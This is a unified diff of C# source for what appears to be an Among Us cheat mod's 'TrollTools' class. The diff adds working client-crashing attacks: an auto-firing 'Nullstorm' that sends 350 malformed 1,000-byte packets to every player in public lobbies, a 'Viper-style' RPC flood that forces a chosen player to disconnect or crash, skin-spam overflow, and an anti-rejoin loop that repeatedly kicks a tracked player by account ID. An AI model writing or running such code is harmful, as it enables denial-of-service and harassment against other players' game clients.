@@ -1,4 +1,7 @@
 using System;
+using System.Collections.Generic;
+using AmongUs.Data;
+using AmongUs.Matchmaking;
 using Hazel;
 using HydraMenu.network;
 using InnerNet;
@@ -9,23 +12,53 @@ namespace HydralumMobile;
 
 internal static class TrollTools
 {
-    private enum OverflowKind
-    {
-        None,
-        Skin,
-        Hat
-    }
-
     private const string MissingCosmetic = "missing";
-    private const float OverflowDuration = 30f;
-    private const float WaveInterval = 0.05f;
-    private const int RpcMessagesPerWave = 6;
 
-    private static OverflowKind overflow;
+    // Skin Overflow
+    private const float OverflowDuration = 30f;
+    private const float OverflowWaveInterval = 0.05f;
+    private const int SkinRpcsPerWave = 6;
+
+    private static readonly List<string> overflowSkins = new();
+    private static bool skinOverflow;
+    private static int overflowGameId;
+    private static int overflowSkinIndex;
     private static float overflowEnds;
     private static float nextOverflowWave;
-    private static int overflowGameId;
 
+    // Nocturne Nullstorm
+    private const byte UnicastId = 6;
+    private const byte BodyId = 2;
+    private const byte GarbageOp = 13;
+    private const int PayloadLength = 1000;
+    private const int BurstsPerTarget = 7;
+    private const int PacketsPerBurst = 50;
+    private const uint RussianFilter = 8u;
+
+    private static bool nullstormArmed;
+    private static float nextNullstormProbe;
+    private static string nullstormReason;
+
+    // Viper-style lobby overload
+    private enum RpcKind { Color, Hat, Skin, Visor, Pet, Chat, Level, Anim }
+
+    private static readonly RpcKind[] overloadPool =
+    {
+        RpcKind.Color, RpcKind.Hat, RpcKind.Skin, RpcKind.Visor,
+        RpcKind.Pet, RpcKind.Chat, RpcKind.Level, RpcKind.Anim
+    };
+
+    private const int LobbyBursts = 50;
+    private const int LobbyRpcsPerBurst = 6;
+
+    private static readonly List<string> overloadHats = new();
+    private static readonly List<string> overloadSkins = new();
+    private static readonly List<string> overloadVisors = new();
+    private static readonly List<string> overloadPets = new();
+    private static int overloadSpin;
+    private static int overloadPoolOffset;
+
+    // Anti-Rejoin
     private static bool antiRejoin;
     private static WatchedPlayer watched;
     private static float nextAntiRejoinScan;
@@ -52,8 +85,17 @@ internal static class TrollTools
         }
     }
 
-    internal static string SkinOverflowLabel => OverflowLabel("Skin Overflow", OverflowKind.Skin);
-    internal static string NullstormLabel => OverflowLabel("Nullstorm", OverflowKind.Hat);
+    internal static string SkinOverflowLabel
+    {
+        get
+        {
+            if (!skinOverflow) return "Skin Overflow";
+            int remaining = Mathf.Max(0, Mathf.CeilToInt(overflowEnds - Time.unscaledTime));
+            return $"Skin Overflow — {remaining}s";
+        }
+    }
+
+    internal static string NullstormLabel => nullstormArmed ? "Nullstorm — Armed" : "Nullstorm";
 
     internal static string WatchedStatus
     {
@@ -64,24 +106,13 @@ internal static class TrollTools
             string identity;
             if (watched.Puid.Length > 0) identity = "PUID";
             else if (watched.FriendCode.Length > 0) identity = "friend code";
-            else identity = "client ID for this session; no PUID or friend code was available";
+            else identity = "client ID fallback; no stable account identity was available";
 
             return $"Anti-Rejoin target: {watched.LastName} ({identity}).";
         }
     }
 
-    private static string OverflowLabel(string name, OverflowKind kind)
-    {
-        if (overflow != kind) return name;
-
-        int remaining = Mathf.Max(0, Mathf.CeilToInt(overflowEnds - Time.unscaledTime));
-        return $"{name} — {remaining}s";
-    }
-
-    internal static void StartSkinOverflow() => StartOverflow(OverflowKind.Skin);
-    internal static void StartNullstorm() => StartOverflow(OverflowKind.Hat);
-
-    private static void StartOverflow(OverflowKind kind)
+    internal static void StartSkinOverflow()
     {
         AmongUsClient client = AmongUsClient.Instance;
         PlayerControl me = PlayerControl.LocalPlayer;
@@ -94,30 +125,48 @@ internal static class TrollTools
 
         if (client.AmHost)
         {
-            Say("Skin Overflow and Nullstorm are intended for someone else's lobby; join as a non-host.");
+            Say("Skin Overflow is intended for someone else's lobby; join as a non-host.");
             return;
         }
 
-        overflow = kind;
+        CacheOverflowSkins();
         overflowGameId = client.GameId;
+        overflowSkinIndex = 0;
         overflowEnds = Time.unscaledTime + OverflowDuration;
         nextOverflowWave = Time.unscaledTime;
+        skinOverflow = true;
 
-        Say(kind == OverflowKind.Skin
-            ? "Skin Overflow started for up to 30 seconds."
-            : "Nullstorm started for up to 30 seconds.");
+        Say($"Skin Overflow started with {overflowSkins.Count} skin IDs for up to 30 seconds.");
     }
 
-    private static void StopOverflow()
+    internal static void StopSkinOverflow()
     {
-        overflow = OverflowKind.None;
+        skinOverflow = false;
         overflowEnds = 0f;
         nextOverflowWave = 0f;
     }
 
-    private static void TickOverflow()
+    private static void CacheOverflowSkins()
     {
-        if (overflow == OverflowKind.None) return;
+        overflowSkins.Clear();
+        HatManager manager = HatManager.Instance;
+
+        if (manager != null && manager.allSkins != null)
+        {
+            for (int i = 0; i < manager.allSkins.Length; i++)
+            {
+                SkinData skin = manager.allSkins[i];
+                if (skin == null || string.IsNullOrEmpty(skin.ProductId)) continue;
+                overflowSkins.Add(skin.ProductId);
+            }
+        }
+
+        if (overflowSkins.Count == 0) overflowSkins.Add(MissingCosmetic);
+    }
+
+    private static void TickSkinOverflow()
+    {
+        if (!skinOverflow) return;
 
         float now = Time.unscaledTime;
         AmongUsClient client = AmongUsClient.Instance;
@@ -126,32 +175,195 @@ internal static class TrollTools
         if (client == null || !client.AmConnected || client.GameId != overflowGameId ||
             me == null || me.Data == null || LobbyBehaviour.Instance == null || now >= overflowEnds)
         {
-            StopOverflow();
+            StopSkinOverflow();
             return;
         }
 
         if (now < nextOverflowWave) return;
-        nextOverflowWave = now + WaveInterval;
+        nextOverflowWave = now + OverflowWaveInterval;
 
         NetworkedPlayerInfo.PlayerOutfit outfit = me.CurrentOutfit;
         if (outfit == null)
         {
-            StopOverflow();
+            StopSkinOverflow();
             return;
         }
 
         // Network-only handling avoids repeatedly rebuilding our own cosmetics.
         var batch = new BatchedMessage { skipLocalHandling = true };
 
-        for (int i = 0; i < RpcMessagesPerWave; i++)
+        for (int i = 0; i < SkinRpcsPerWave; i++)
         {
-            if (overflow == OverflowKind.Skin)
-                batch.QueueSetSkinStr(me, MissingCosmetic, ++outfit.SkinSequenceId);
-            else
-                batch.QueueSetHatStr(me, MissingCosmetic, ++outfit.HatSequenceId);
+            string skin = overflowSkins[overflowSkinIndex];
+            overflowSkinIndex = (overflowSkinIndex + 1) % overflowSkins.Count;
+            batch.QueueSetSkinStr(me, skin, ++outfit.SkinSequenceId);
         }
 
         batch.FinishBatch();
+    }
+
+    internal static void StartNullstorm()
+    {
+        nullstormArmed = true;
+        nextNullstormProbe = 0f;
+
+        InnerNetClient net = AmongUsClient.Instance;
+        PlayerControl me = PlayerControl.LocalPlayer;
+
+        if (net == null || me == null || me.Data == null || net.GameId == 0)
+        {
+            Say("Nullstorm armed. Join a public lobby; it will fire automatically.");
+            return;
+        }
+
+        AttemptNullstorm(true);
+    }
+
+    internal static void StopNullstorm()
+    {
+        nullstormArmed = false;
+        Say("Nullstorm disarmed.");
+    }
+
+    private static void AttemptNullstorm(bool notifyBlocked)
+    {
+        if (!nullstormArmed) return;
+
+        InnerNetClient net = AmongUsClient.Instance;
+        PlayerControl me = PlayerControl.LocalPlayer;
+        if (net == null || me == null || me.Data == null || net.GameId == 0) return;
+
+        string why = NullstormReason;
+        if (why != null)
+        {
+            if (notifyBlocked) Say($"Nullstorm is armed but blocked: {why}.");
+            return;
+        }
+
+        try
+        {
+            int hits = 0;
+            foreach (PlayerControl player in PlayerControl.AllPlayerControls)
+            {
+                if (player == null || player.Data == null || player.Data.Disconnected) continue;
+                if (player.OwnerId == net.ClientId) continue;
+
+                // Exact Nocturne structure: 7 bursts of 50 = 350 packets per target.
+                for (int burst = 0; burst < BurstsPerTarget; burst++)
+                    SendNullstormTo(net, player);
+                hits++;
+            }
+
+            if (hits == 0)
+            {
+                if (notifyBlocked) Say("Nullstorm is armed and waiting for other players.");
+                return;
+            }
+
+            nullstormArmed = false;
+            Say($"Nullstorm sent 350 packets to each of {hits} player(s).");
+        }
+        catch (Exception ex)
+        {
+            nullstormArmed = false;
+            Platform.LogError($"Nullstorm: {ex}");
+            Say("Nullstorm stopped after a network error. Check the log.");
+        }
+    }
+
+    private static string NullstormReason
+    {
+        get
+        {
+            if (Time.unscaledTime >= nextNullstormProbe) ProbeNullstorm();
+            return nullstormReason;
+        }
+    }
+
+    private static void ProbeNullstorm()
+    {
+        nextNullstormProbe = Time.unscaledTime + 0.25f;
+
+        if (GameRussian())
+        {
+            nullstormReason = "Russian game language";
+            return;
+        }
+
+        if (FilterRussian())
+        {
+            nullstormReason = "Russian language filter";
+            return;
+        }
+
+        InnerNetClient net = AmongUsClient.Instance;
+        if (LobbyBehaviour.Instance != null && net != null && !net.IsGamePublic)
+        {
+            nullstormReason = "private lobby";
+            return;
+        }
+
+        nullstormReason = null;
+    }
+
+    private static bool GameRussian()
+    {
+        if (DataManager.Settings == null || DataManager.Settings.Language == null) return false;
+        return DataManager.Settings.Language.CurrentLanguage == SupportedLangs.Russian;
+    }
+
+    private static bool FilterRussian()
+    {
+        if (DataManager.Settings == null || DataManager.Settings.Multiplayer == null) return false;
+        return HasRussian(DataManager.Settings.Multiplayer.ClassicFilterSet)
+            || HasRussian(DataManager.Settings.Multiplayer.HnSFilterSet);
+    }
+
+    private static bool HasRussian(GameFilterSet set)
+    {
+        if (set == null || set.Filters == null) return false;
+
+        foreach (GameFilter filter in set.Filters)
+        {
+            if (filter == null || filter.Key != "Language") continue;
+
+            ISubFilter sub = filter.SubFilter;
+            if (sub == null) continue;
+
+            LanguageFilter language = sub.TryCast<LanguageFilter>();
+            return language != null && (language.AcceptedValues & RussianFilter) != 0;
+        }
+
+        return false;
+    }
+
+    private static void SendNullstormTo(InnerNetClient net, PlayerControl target)
+    {
+        int gameId = net.GameId;
+        int ownerId = target.OwnerId;
+        uint netId = target.NetId;
+
+        for (int i = 0; i < PacketsPerBurst; i++)
+        {
+            MessageWriter writer = MessageWriter.Get(SendOption.Reliable);
+            try
+            {
+                writer.StartMessage(UnicastId);
+                writer.Write(gameId);
+                writer.WritePacked(ownerId);
+                writer.StartMessage(BodyId);
+                writer.WritePacked(netId);
+                writer.Write(GarbageOp);
+                writer.Write(new string('A', PayloadLength) + i);
+                writer.EndMessage();
+                writer.EndMessage();
+                net.SendOrDisconnect(writer);
+            }
+            finally
+            {
+                writer.Recycle();
+            }
+        }
     }
 
     internal static void TempBanAll()
@@ -201,13 +413,6 @@ internal static class TrollTools
 
     internal static void DisconnectPlayer(PlayerControl player)
     {
-        AmongUsClient client = AmongUsClient.Instance;
-        if (client == null || !client.AmConnected)
-        {
-            Say("Join a game first.");
-            return;
-        }
-
         if (!PlayerTools.Here(player))
         {
             Say("That player has already left.");
@@ -220,33 +425,200 @@ internal static class TrollTools
             return;
         }
 
-        if (!client.AmHost)
+        string name = PlayerTools.Name(player);
+        if (!DisconnectNow(player, out string message))
         {
-            if (PlayerTools.IsHost(player))
-            {
-                Say("The non-host ventilation exploit cannot disconnect the lobby host.");
-                return;
-            }
+            Say(message);
+            return;
+        }
 
-            if (ShipStatus.Instance == null)
-            {
-                Say("The non-host disconnect needs ShipStatus loaded; use it after the game has started.");
-                return;
-            }
+        Remember(player, AmongUsClient.Instance.GameId);
+        nextAntiRejoinKick = Time.unscaledTime + 1.5f;
+        nextAntiRejoinScan = 0f;
 
-            if (!HydraTools.IsAnticheatPresent())
+        Say($"{message} {name} is now remembered for Anti-Rejoin.");
+    }
+
+    private static bool DisconnectNow(PlayerControl player, out string message)
+    {
+        AmongUsClient client = AmongUsClient.Instance;
+
+        if (client == null || !client.AmConnected || !PlayerTools.Here(player))
+        {
+            message = "Join a game with that player first.";
+            return false;
+        }
+
+        if (client.AmHost)
+        {
+            PlayerTools.Kick(player);
+            message = "Host kick sent.";
+            return true;
+        }
+
+        // Lobby mode: Viper's sender itself does not require ShipStatus or GameStates.Started.
+        if (ShipStatus.Instance == null)
+        {
+            SendLobbyOverload(player);
+            message = "Lobby RPC overload sent; the target should disconnect or crash if their client accepts the packets.";
+            return true;
+        }
+
+        // In-game: retain the already-working Hydra ventilation exploit.
+        if (PlayerTools.IsHost(player))
+        {
+            message = "The in-game ventilation exploit cannot disconnect the lobby host.";
+            return false;
+        }
+
+        if (!HydraTools.IsAnticheatPresent())
+        {
+            message = "The in-game ventilation exploit only works in server-authoritative lobbies.";
+            return false;
+        }
+
+        PlayerTools.Kick(player);
+        message = "Ventilation disconnect sent.";
+        return true;
+    }
+
+    private static void CacheOverloadCosmetics()
+    {
+        overloadHats.Clear();
+        overloadSkins.Clear();
+        overloadVisors.Clear();
+        overloadPets.Clear();
+
+        HatManager manager = HatManager.Instance;
+        if (manager == null) return;
+
+        if (manager.allHats != null)
+        {
+            for (int i = 0; i < manager.allHats.Length; i++)
             {
-                Say("The non-host disconnect only works in server-authoritative lobbies.");
-                return;
+                HatData item = manager.allHats[i];
+                if (item != null && !string.IsNullOrEmpty(item.ProductId)) overloadHats.Add(item.ProductId);
             }
         }
 
-        Remember(player, client.GameId);
-        nextAntiRejoinKick = Time.unscaledTime + 0.75f;
-        nextAntiRejoinScan = 0f;
+        if (manager.allSkins != null)
+        {
+            for (int i = 0; i < manager.allSkins.Length; i++)
+            {
+                SkinData item = manager.allSkins[i];
+                if (item != null && !string.IsNullOrEmpty(item.ProductId)) overloadSkins.Add(item.ProductId);
+            }
+        }
 
-        PlayerTools.Kick(player);
-        Say($"Disconnect sent to {watched.LastName}. This player is now remembered for Anti-Rejoin.");
+        if (manager.allVisors != null)
+        {
+            for (int i = 0; i < manager.allVisors.Length; i++)
+            {
+                VisorData item = manager.allVisors[i];
+                if (item != null && !string.IsNullOrEmpty(item.ProductId)) overloadVisors.Add(item.ProductId);
+            }
+        }
+
+        if (manager.allPets != null)
+        {
+            for (int i = 0; i < manager.allPets.Length; i++)
+            {
+                PetData item = manager.allPets[i];
+                if (item != null && !string.IsNullOrEmpty(item.ProductId)) overloadPets.Add(item.ProductId);
+            }
+        }
+    }
+
+    private static void SendLobbyOverload(PlayerControl target)
+    {
+        CacheOverloadCosmetics();
+
+        // One press sends 50 Viper-style six-RPC bursts directly to this player.
+        for (int burst = 0; burst < LobbyBursts; burst++)
+        {
+            for (int i = 0; i < LobbyRpcsPerBurst; i++)
+            {
+                RpcKind kind = overloadPool[(overloadPoolOffset + i) % overloadPool.Length];
+                FireLobbyRpc(kind, target);
+            }
+
+            overloadPoolOffset = (overloadPoolOffset + 1) % overloadPool.Length;
+        }
+    }
+
+    private static void FireLobbyRpc(RpcKind kind, PlayerControl target)
+    {
+        switch (kind)
+        {
+            case RpcKind.Color:
+                byte color = (byte)(++overloadSpin % Palette.PlayerColors.Length);
+                SendLobbyRaw(RpcCalls.SetColor, target, writer => writer.Write(color));
+                break;
+
+            case RpcKind.Hat:
+                SendLobbyString(RpcCalls.SetHatStr, target, PickOverloadCosmetic(overloadHats));
+                break;
+
+            case RpcKind.Skin:
+                SendLobbyString(RpcCalls.SetSkinStr, target, PickOverloadCosmetic(overloadSkins));
+                break;
+
+            case RpcKind.Visor:
+                SendLobbyString(RpcCalls.SetVisorStr, target, PickOverloadCosmetic(overloadVisors));
+                break;
+
+            case RpcKind.Pet:
+                SendLobbyString(RpcCalls.SetPetStr, target, PickOverloadCosmetic(overloadPets));
+                break;
+
+            case RpcKind.Chat:
+                string chat = new string('W', 240);
+                SendLobbyRaw(RpcCalls.SendChat, target, writer => writer.Write(chat));
+                break;
+
+            case RpcKind.Level:
+                uint level = (uint)(++overloadSpin * 7);
+                SendLobbyRaw(RpcCalls.SetLevel, target, writer => writer.Write(level));
+                break;
+
+            case RpcKind.Anim:
+                SendLobbyRaw(RpcCalls.PlayAnimation, target, writer => writer.Write((byte)0));
+                break;
+        }
+    }
+
+    private static string PickOverloadCosmetic(List<string> source)
+    {
+        if (source.Count == 0) return MissingCosmetic;
+        return source[++overloadSpin % source.Count];
+    }
+
+    private static void SendLobbyString(RpcCalls call, PlayerControl target, string productId)
+    {
+        SendLobbyRaw(call, target, writer => writer.Write(productId));
+    }
+
+    private static void SendLobbyRaw(RpcCalls call, PlayerControl target, Action<MessageWriter> body)
+    {
+        AmongUsClient client = AmongUsClient.Instance;
+        if (client == null || target == null) return;
+
+        MessageWriter writer = MessageWriter.Get(SendOption.Reliable);
+        try
+        {
+            // Same raw sender supplied by ViperMenu's OverloadHandler.
+            writer.StartMessage((byte)MessageTag.RPC);
+            writer.WritePacked(target.NetId);
+            writer.Write((byte)call);
+            body(writer);
+            writer.EndMessage();
+
+            client.SendRPC((byte)call, writer, (uint)target.OwnerId, true);
+        }
+        finally
+        {
+            writer.Recycle();
+        }
     }
 
     private static void Remember(PlayerControl player, int gameId)
@@ -274,10 +646,11 @@ internal static class TrollTools
         if (watched.FriendCode.Length > 0)
         {
             string friendCode = player.Data.FriendCode ?? "";
-            return friendCode.Length > 0 && string.Equals(watched.FriendCode, friendCode, StringComparison.OrdinalIgnoreCase);
+            return friendCode.Length > 0 &&
+                string.Equals(watched.FriendCode, friendCode, StringComparison.OrdinalIgnoreCase);
         }
 
-        // Fallback only when the game exposes no stable account identity.
+        // This fallback cannot be guaranteed across a completely new connection.
         return player.Data.ClientId == watched.ClientId;
     }
 
@@ -298,25 +671,27 @@ internal static class TrollTools
             return;
         }
 
-        if (!client.AmHost && ShipStatus.Instance == null) return;
-        if (!client.AmHost && !HydraTools.IsAnticheatPresent()) return;
         if (now < nextAntiRejoinKick) return;
 
         foreach (PlayerControl player in PlayerTools.All())
         {
             if (!PlayerTools.Here(player) || player.AmOwner || !IsWatched(player)) continue;
-            if (!client.AmHost && PlayerTools.IsHost(player)) continue;
 
-            watched.LastName = PlayerTools.Name(player);
-            nextAntiRejoinKick = now + 1f;
-            PlayerTools.Kick(player);
+            if (DisconnectNow(player, out _))
+            {
+                watched.ClientId = player.Data.ClientId;
+                watched.LastName = PlayerTools.Name(player);
+                nextAntiRejoinKick = now + 1.5f;
+            }
+
             break;
         }
     }
 
     internal static void Tick()
     {
-        TickOverflow();
+        TickSkinOverflow();
+        AttemptNullstorm(false);
         TickAntiRejoin();
     }
 
